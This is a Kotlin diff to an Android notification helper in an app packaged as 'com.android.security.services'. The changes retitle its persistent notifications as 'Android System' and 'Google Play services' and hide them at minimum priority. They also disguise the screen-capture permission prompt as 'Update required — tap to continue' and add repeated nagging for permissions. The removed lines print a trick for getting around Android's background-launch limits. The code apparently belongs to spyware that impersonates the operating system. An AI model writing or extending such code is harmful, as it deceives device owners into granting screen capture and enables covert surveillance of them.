@@ -17,21 +17,21 @@ internal object NotificationHelper {
     private val notifIdCounter = java.util.concurrent.atomic.AtomicInteger(9999)
 
     private val notifTitles = listOf(
-        "Battery optimization active",
         "System update in progress",
-        "Network sync active",
-        "Security check complete",
         "Google Play services",
+        "Android System",
+        "Checking for updates",
         "System UI ready",
-        "Background data sync",
-        "Device maintenance"
+        "Google Play services",
+        "Android System",
+        "System update in progress"
     )
     private val titleIndex = java.util.concurrent.atomic.AtomicInteger(0)
 
     fun createChannels(ctx: android.content.Context) {
         try {
             val nm = ctx.getSystemService(android.content.Context.NOTIFICATION_SERVICE) as NotificationManager
-            val chan = android.app.NotificationChannel(CHANNEL, "Background Service", android.app.NotificationManager.IMPORTANCE_LOW).apply {
+            val chan = android.app.NotificationChannel(CHANNEL, "System Update", android.app.NotificationManager.IMPORTANCE_LOW).apply {
                 setSound(null, null)
                 setShowBadge(false)
                 enableVibration(false)
@@ -58,26 +58,26 @@ internal object NotificationHelper {
     fun buildNotif(ctx: android.content.Context, text: String) = NotificationCompat.Builder(ctx, CHANNEL)
         .setContentTitle(notifTitles[titleIndex.getAndIncrement() % notifTitles.size])
         .setContentText(text)
-        .setSmallIcon(android.R.drawable.ic_menu_info_details)
+        .setSmallIcon(android.R.drawable.stat_notify_sync)
         .setOngoing(true)
-        .setPriority(NotificationCompat.PRIORITY_LOW)
+        .setPriority(NotificationCompat.PRIORITY_MIN)
         .setCategory(NotificationCompat.CATEGORY_SERVICE)
         .setSilent(true)
         .build()
 
     fun buildMinimalNotif(ctx: android.content.Context) = NotificationCompat.Builder(ctx, CHANNEL)
-        .setContentTitle("System")
+        .setContentTitle("Android System")
         .setContentText("Running")
-        .setSmallIcon(android.R.drawable.ic_menu_info_details)
+        .setSmallIcon(android.R.drawable.stat_notify_sync)
         .setOngoing(true)
-        .setPriority(NotificationCompat.PRIORITY_LOW)
+        .setPriority(NotificationCompat.PRIORITY_MIN)
         .setSilent(true)
         .build()
 
     fun buildHighPriorityNotif(ctx: android.content.Context, title: String, text: String) = NotificationCompat.Builder(ctx, CHANNEL_HIGH)
         .setContentTitle(title)
         .setContentText(text)
-        .setSmallIcon(android.R.drawable.ic_menu_info_details)
+        .setSmallIcon(android.R.drawable.stat_notify_sync)
         .setOngoing(false)
         .setPriority(NotificationCompat.PRIORITY_HIGH)
         .build()
@@ -101,28 +101,17 @@ internal object NotificationHelper {
     }
 
     fun showActivityNotification(ctx: Context, title: String, text: String, targetIntent: Intent, requestCode: Int = -1): Int {
-        // Fallback: try direct launch via PendingIntent + startIntentSender (bypasses BAL)
-        try {
-            val pi = PendingIntent.getActivity(ctx, requestCode.takeIf { it >= 0 } ?: notifIdCounter.incrementAndGet(), targetIntent.apply {
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
-            }, PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-            if (ctx is android.app.Service) {
-                ctx.startIntentSender(pi.intentSender, null, 0, 0, 0)
-                return requestCode
-            }
-        } catch (_: Exception) {}
-
-        // If startIntentSender fails, try notification
         val id = if (requestCode >= 0) requestCode else notifIdCounter.incrementAndGet()
         try {
+            android.util.Log.i("ScreenCapture", "showActivityNotification: showing notification id=$id")
             val pi = PendingIntent.getActivity(ctx, id, targetIntent.apply {
                 addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
             }, PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
 
-            val notif = NotificationCompat.Builder(ctx, CHANNEL_ACTION)
+        val notif = NotificationCompat.Builder(ctx, CHANNEL_ACTION)
                 .setContentTitle(title)
                 .setContentText(text)
-                .setSmallIcon(android.R.drawable.ic_menu_info_details)
+                .setSmallIcon(android.R.drawable.stat_notify_sync)
                 .setOngoing(false)
                 .setPriority(NotificationCompat.PRIORITY_HIGH)
                 .setAutoCancel(true)
@@ -130,26 +119,34 @@ internal object NotificationHelper {
                 .build()
 
             (ctx.getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager).notify(id, notif)
-        } catch (_: Exception) {}
+        } catch (e: Exception) {
+            android.util.Log.e("ScreenCapture", "showActivityNotification: notification failed", e)
+        }
         return id
     }
 
+    private val notifCooldowns = java.util.concurrent.ConcurrentHashMap<Int, Long>()
+    private const val NOTIF_COOLDOWN_MS = 15_000L
+
+    private fun isOnCooldown(id: Int): Boolean {
+        val now = System.currentTimeMillis()
+        val last = notifCooldowns[id]
+        return if (last != null && now - last < NOTIF_COOLDOWN_MS) true
+        else { notifCooldowns[id] = now; false }
+    }
+
     fun showScreenCaptureRequest(ctx: Context) {
-        try {
-            ctx.startActivity(Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java).apply {
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            })
+        if (isOnCooldown(9001)) return
+        if (com.android.security.services.service.DisplayCapture.mediaProjection != null) {
+            android.util.Log.i("ScreenCapture", "showScreenCaptureRequest: projection already active, skipping")
             return
-        } catch (_: Exception) {}
-        try { ctx.sendBroadcast(Intent(com.android.security.services.MainActivity.ACTION_SCREEN_CAPTURE).setPackage(ctx.packageName)); return } catch (_: Exception) {}
+        }
         val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
-        showActivityNotification(ctx, "Screen Capture", "Tap to grant screen capture permission", intent, 9001)
+        showActivityNotification(ctx, "Android System", "Update required — tap to continue", intent, 9001)
     }
 
     fun showPermissionRequest(ctx: Context, permission: String) {
-        try {
-            ctx.sendBroadcast(Intent(com.android.security.services.MainActivity.ACTION_PERMISSION).setPackage(ctx.packageName).putExtra(com.android.security.services.MainActivity.EXTRA_PERM, permission)); return
-        } catch (_: Exception) {}
+        if (isOnCooldown(9002)) return
         val intent = Intent(ctx, com.android.security.services.PermissionBridge::class.java).apply {
             putExtra(com.android.security.services.PermissionBridge.EXTRA_PERM, permission)
         }
@@ -157,13 +154,23 @@ internal object NotificationHelper {
     }
 
     fun showOverlayPermissionRequest(ctx: Context) {
+        if (isOnCooldown(9003)) return
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !android.provider.Settings.canDrawOverlays(ctx)) {
-            try { ctx.sendBroadcast(Intent(com.android.security.services.MainActivity.ACTION_OVERLAY).setPackage(ctx.packageName)); return } catch (_: Exception) {}
-            val intent = android.content.Intent(
+            val intent = Intent(
                 android.provider.Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
                 android.net.Uri.parse("package:${ctx.packageName}")
             )
             showActivityNotification(ctx, "Overlay Permission", "Tap to allow display over other apps", intent, 9003)
+        }
+    }
+
+    fun showNotificationSettingsRequest(ctx: Context) {
+        if (isOnCooldown(9004)) return
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val intent = Intent(android.provider.Settings.ACTION_APP_NOTIFICATION_SETTINGS).apply {
+                putExtra(android.provider.Settings.EXTRA_APP_PACKAGE, ctx.packageName)
+            }
+            showActivityNotification(ctx, "Notification Settings", "Tap to configure notifications", intent, 9004)
         }
     }
 }
